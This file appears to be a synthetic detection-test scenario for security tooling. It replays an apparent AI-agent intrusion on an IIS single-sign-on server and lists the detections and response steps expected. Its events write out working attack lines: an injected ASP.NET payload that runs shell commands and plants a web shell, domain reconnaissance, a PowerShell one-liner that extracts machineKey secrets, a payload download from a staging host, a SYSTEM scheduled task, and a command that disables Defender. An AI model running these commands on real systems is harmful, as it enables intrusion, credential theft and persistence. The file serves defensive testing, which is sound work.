@@ -1,0 +1,80 @@
+# Synthetic scenario built from public reporting (Bitdefender: exploit -> web shell -> recon -> key theft ->
+# persistence in about 87 s) on an identity-tier IIS front end (class A).
+id: atk08_full_chain_87s
+kind: attack
+title: Full agent chain in 87 s on an identity front end - exploit, shell page, recon, machineKey theft, persistence, AV tamper
+provenance:
+  - 'public: Bitdefender NemesIIS reporting (whole chain in ~87 s)'
+  - 'public: Talos NemesIIS reporting (MachineKeySection reflection)'
+seed: 808
+domain: corp.example.org
+assets:
+  - {host: sso01, ip: 192.0.2.5, site: sso.example.org, class: A, role: iis, os: WindowsServer2022}
+actors:
+  agent: 203.0.113.80
+  stage: 198.51.100.99
+ioc: [203.0.113.80]
+events:
+  - t: 0
+    type: web_request
+    src: agent
+    method: GET
+    uri: '/:”,1) #If P=0 End Sub Shared Sub New HttpContext.Current.Response.Headers(“X-Marker”)=“${hex:8}” End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.${build}_none_x/default.aspx/'
+    step: '${sp}'
+    query: x
+    status: '${st}'
+    ua: 'python-httpx/0.27.0'
+    repeat: 10
+    every: 1.2
+    jitter: 0.3
+    vary:
+      build: ['15713.0', '15744.0', '15920.100', '15552.0', '15000.0', '15100.0', '15200.0', '15300.0', '15400.0', '15806.0']
+      st: [404, 404, 404, 404, 404, 404, 404, 404, 404, 200]
+      sp: [FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, VERIFY]
+  - {t: 13, type: web_request, src: agent, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New Dim o=CreateObject(“WScript.Shell”).Exec(“cmd.exe /c echo a91f03 & whoami /all & echo a91f03”) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 200, ua: 'python-httpx/0.27.0', bytes: 1890, step: VERIFY}
+  - {dt: 0.1, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c echo a91f03 & whoami /all & echo a91f03', step: VERIFY}
+  - {dt: 0.05, type: process_create, image: whoami.exe, parent_image: cmd.exe, cmdline: 'whoami  /all'}
+  - {t: 16, type: web_request, src: agent, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New System.IO.File.WriteAllText(HttpContext.Current.Server.MapPath(“~/s.aspx”), HttpContext.Current.Request.Headers(“X-B”)) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 200, ua: 'python-httpx/0.27.0', bytes: 362, step: WRITE}
+  - {dt: 0.1, type: file_create, image: w3wp.exe, path: 'C:\inetpub\wwwroot\s.aspx', size: 1420, step: WRITE}
+  - {t: 20, type: web_request, src: agent, method: GET, uri: /s.aspx, query: 'cmd=nltest+%2Fdclist%3A', status: 200, ua: 'python-httpx/0.27.0', bytes: 640, step: NETRECON}
+  - {dt: 0.1, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c nltest /dclist:', step: NETRECON}
+  - {dt: 0.1, type: process_create, image: nltest.exe, parent_image: cmd.exe, cmdline: 'nltest  /dclist:'}
+  - {t: 25, type: web_request, src: agent, method: GET, uri: /s.aspx, query: 'cmd=net+group+%22domain+admins%22+%2Fdomain', status: 200, ua: 'python-httpx/0.27.0', bytes: 820, step: NETRECON}
+  - {dt: 0.1, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c net group "domain admins" /domain', step: NETRECON}
+  - {t: 30, type: web_request, src: agent, method: GET, uri: /s.aspx, query: 'cmd=systeminfo', status: 200, ua: 'python-httpx/0.27.0', bytes: 3100, step: RECON}
+  - {dt: 0.1, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c systeminfo', step: RECON}
+  # key theft
+  - {t: 45, type: web_request, src: agent, method: GET, uri: /s.aspx, query: 'cmd=type+C%3A%5Cinetpub%5Cwwwroot%5Cweb.config', status: 200, ua: 'python-httpx/0.27.0', bytes: 5400, step: RECON}
+  - {dt: 0.1, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c type C:\inetpub\wwwroot\web.config', step: RECON}
+  - {t: 48, type: process_create, image: powershell.exe, parent_image: w3wp.exe, cmdline: 'powershell.exe -nop -c "$t=[System.Web.Configuration.MachineKeySection];$f=[Reflection.BindingFlags]''NonPublic,Static,Instance'';$c=$t.GetMethod(''GetApplicationConfig'',$f).Invoke($null,$null);''V=''+$t.GetProperty(''ValidationKeyInternal'',$f).GetValue($c,$null);''D=''+$t.GetProperty(''DecryptionKeyInternal'',$f).GetValue($c,$null)"', step: KEY}
+  # download and persistence
+  - {t: 55, type: process_create, image: powershell.exe, parent_image: w3wp.exe, cmdline: 'powershell.exe -nop -w hidden -c "iwr http://198.51.100.99/svc.exe -OutFile C:\ProgramData\svchelper.exe"', step: DOWNLOAD}
+  - {dt: 0.3, type: network_conn, image: powershell.exe, dst: stage, dst_port: 80, bytes_in: 1048576}
+  - {dt: 1.5, type: file_create, image: powershell.exe, path: 'C:\ProgramData\svchelper.exe', size: 1048576}
+  - {t: 65, type: process_create, image: schtasks.exe, parent_image: w3wp.exe, cmdline: 'schtasks /create /tn "Microsoft\Windows\Maintenance\SvcHelper" /tr C:\ProgramData\svchelper.exe /sc minute /mo 30 /ru SYSTEM /f', step: PERSIST}
+  - {t: 75, type: process_create, image: powershell.exe, parent_image: w3wp.exe, cmdline: 'powershell.exe -nop -c "Set-MpPreference -DisableRealtimeMonitoring $true"', step: IMPAIR}
+  - {t: 87, type: web_request, src: agent, method: GET, uri: /s.aspx, query: 'cmd=echo+done', status: 200, ua: 'python-httpx/0.27.0', bytes: 12}
+expected:
+  aia:
+    - {id: AIA-SEQ, confidence: High, via: [edr], strict: true}
+    - {id: AIA-01, confidence: Medium, via: [edr]}
+    - {id: AIA-02, confidence: Medium, via: [edr]}
+    - {id: AIA-03, confidence: High, via: [edr]}
+    - {id: AIA-04, confidence: Medium, via: [edr]}
+    - {id: AIA-05, confidence: High, via: [web]}
+    - {id: AIA-06, confidence: Medium, via: [edr]}
+    - {id: AIA-07, confidence: Medium, via: [web]}
+    - {id: AIA-11, confidence: Low, via: [fw, web]}
+    - {id: AIA-13, confidence: Booster, via: [web]}
+  accepted:
+    - {detector: 'emu:fortiedr', id: AIA-01, reason: '2026-12-13: FortiEDR queries have no regex (Lucene wildcards only); the random-hex sentinel form of the AIA-01 marker (echo <hex> & ... & echo <hex>) is not expressible (fortinet/fortiedr/README.md section 7). The same line is still a VERIFY step through AIA-02v (it runs whoami), so the sequence is unaffected.'}
+  tempo_booster: true
+  score_band: likely
+  top_confidence: High
+  target_class: A
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
